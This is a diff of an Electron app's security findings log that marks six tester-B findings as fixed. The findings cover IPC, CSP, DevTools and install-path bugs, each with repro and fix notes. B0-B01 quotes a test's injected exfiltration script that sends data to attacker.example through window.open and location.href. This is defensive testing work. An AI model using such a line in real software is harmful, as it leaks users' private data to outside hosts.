@@ -7,42 +7,42 @@ in a clean path. Every finding has a test marked `test.fails` / `test.fail` with
 ## B0-B01 — Any https URL from the renderer opens in the system browser with no gesture, confirmation or rate limit (CSP exfiltration bypass)
 - Severity: Medium
 - Module: src/main (src/main/index.ts:31-35, 55-58, 61-64)
-- Found by: tester-B · Status: open
+- Found by: tester-B · Status: fixed (eb34283)
 - Repro: `tests/e2e/security.spec.ts` › "B0-B01: programmatic navigation/window.open does not silently open the system browser". Injected script runs `window.open('https://attacker.example/c?d=<data>')` six times in a loop, then `location.href = 'https://attacker.example/nav?d=secret'`.
 - Expected / Actual: CSP `connect-src 'self'` blocks fetch/XHR/beacon/WebSocket/img to other hosts (verified), so a renderer XSS (M3 renders job descriptions) should have no route off the machine. Opening an external link should need a real user click on a link, and either a confirmation or a rate limit. / `will-navigate` and `setWindowOpenHandler` send every https URL straight to `shell.openExternal`. The recorder caught all 7 URLs, query strings included, with no user action. Injected script can send resume, profile or salary data to any host through the user's browser, and can flood the browser with tabs. Possible fix: route external opens through a dedicated main-side path that requires a user gesture (or a confirm dialog showing the host). Treat programmatic `location` changes as plain denies, not as "open externally".
 
 ## B0-B02 — DevTools are reachable in the packaged production app
 - Severity: Low
 - Module: src/main (src/main/index.ts:76-89; no `Menu` is set anywhere)
-- Found by: tester-B · Status: open
+- Found by: tester-B · Status: fixed (eb34283)
 - Repro: `ROZGAR_PACKAGED_EXE=<packaged exe> npx playwright test packaged` › "B0-B02". By hand: package with `npx electron-builder --mac dir --arm64 -c.directories.output=/tmp/pkg`, launch, then View › Toggle Developer Tools (Alt+Cmd+I).
 - Expected / Actual: production builds disable DevTools (`webPreferences.devTools: !app.isPackaged`) and replace the default menu (no `toggleDevTools` role). / In the packaged app `app.isPackaged === true`, the default menu still has `toggledevtools`, and `webContents.openDevTools()` opens. Anyone at the keyboard, or a user talked into pasting a snippet (self-XSS), gets a console with the full `window.rozgar` bridge (`secrets.set`, `data.export`, `data.wipe`, …). Low, because local access is already a residual risk (§6). It does break the "renderer = least privilege" principle in shipped builds.
 
 ## B0-B03 — Install paths containing `[`, `]` or `~` make every IPC call fail with FORBIDDEN_SENDER
 - Severity: Medium
 - Module: src/main (src/main/index.ts:13, src/main/security.ts:36-37)
-- Found by: tester-B · Status: open
+- Found by: tester-B · Status: fixed (eb34283)
 - Repro: `tests/e2e/security.spec.ts` › "install path with special characters" › `B0-B03 [brackets]` and `B0-B03 tilde~`. These copy the built `out/` into such a directory and call `ping`. Unit repro: `tests/security/urls-and-sender.test.ts` › "B0-B03".
 - Expected / Actual: the app's own page is trusted wherever it is installed. / main builds the expected URL with Node's `pathToFileURL`, which encodes `[`→`%5B`, `]`→`%5D` and `~`→`%7E`. Chromium leaves these characters raw in `frame.url`. `URL.pathname` does not normalise percent-encoding, so the exact compare fails. The page loads but every `window.rozgar.*` call rejects with `RozgarIpcError:FORBIDDEN_SENDER`. It fails closed, so this is not a security hole, but the app is unusable. `~` is common in Windows 8.3 short paths (e.g. `C:\Users\MUNEEB~1\…`). I couldn't check Windows directly. Possible fix: compare decoded paths (`fileURLToPath` on both sides, case-folded on win32), or record the URL main actually loaded (`did-finish-load` → `webContents.getURL()`).
 
 ## B0-B04 — App renders a blank error page when the install path contains `%`
 - Severity: Low
 - Module: src/main (src/main/index.ts:102)
-- Found by: tester-B · Status: open
+- Found by: tester-B · Status: fixed (eb34283)
 - Repro: `tests/e2e/security.spec.ts` › "install path with special characters" › `B0-B04 pct%41`.
 - Expected / Actual: the renderer loads from any directory. / `win.loadFile(path)` does not escape `%` in the path, so `…/pct%41/…` resolves to `…/pctA/…` and the window shows `chrome-error://chromewebdata/`. Possible fix: `win.loadURL(pathToFileURL(indexPath).href)`, the same URL the sender check uses (fix this together with B0-B03).
 
 ## B0-B05 — INVALID_INPUT issues echo attacker-supplied keys verbatim and have no size bound
 - Severity: Low
 - Module: src/main/ipc (src/main/ipc/router.ts:58-69)
-- Found by: tester-B · Status: open
+- Found by: tester-B · Status: fixed (f4389e4)
 - Repro: `tests/security/ipc-fuzz.test.ts` › "B0-B05". `dispatch('jobs.list', ev, {<100k unknown keys>})`. With 1M keys the response is about 12.9 MB.
 - Expected / Actual: `IpcError.issues` carries "paths + messages only, never the rejected values" (ipc-channels.ts:62), and the envelope stays small. / zod's `unrecognized_keys` message is `Unrecognized keys: "k0", "k1", …`, which lists every unknown key. `MAX_ISSUES` caps the number of issues but not the length of a message. Input content is echoed back, and whoever logs `err.message` later (§4.11) gets an unbounded string. Possible fix: map `unrecognized_keys` to a fixed message (e.g. `Unrecognized key(s)`) and truncate `message`/`path` to about 200 chars.
 
 ## B0-B06 — Router can still throw raw across IPC (output validation and onInternalError are outside the try)
 - Severity: Medium
 - Module: src/main/ipc (src/main/ipc/router.ts:116, 120)
-- Found by: tester-B · Status: open
+- Found by: tester-B · Status: fixed (f4389e4)
 - Repro: `tests/security/ipc-fuzz.test.ts` › the two "B0-B06" tests: (a) a handler returns an object whose getter throws (e.g. a lazy DB row or class instance), (b) `onInternalError` itself throws (logger hits a full disk or EPIPE).
 - Expected / Actual: M0 card: "IPC router … returns a typed error, never throws raw". / In both cases `dispatch` rejects. `ipcMain.handle` then sends `Error invoking remote method '<ch>': Error: <message>` to the renderer, so the internal error message (which could include paths or SQL) reaches the renderer and bypasses the `INTERNAL` envelope. Possible fix: wrap output parsing and the `onInternalError` call in try/catch and return `fail('INTERNAL', 'Internal error')`. A final catch-all in `register()` would also work.
 
